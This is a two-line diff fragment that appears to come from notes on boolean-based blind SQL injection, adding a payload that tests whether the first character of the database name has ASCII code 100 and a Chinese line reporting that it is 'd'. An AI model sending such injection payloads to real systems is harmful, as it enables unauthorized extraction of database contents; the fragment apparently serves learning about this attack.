@@ -1,0 +1,2 @@
+1' AND ASCII(SUBSTRING(DATABASE(),1,1))=100#
+最终精确地得出第一个字符为100，即d
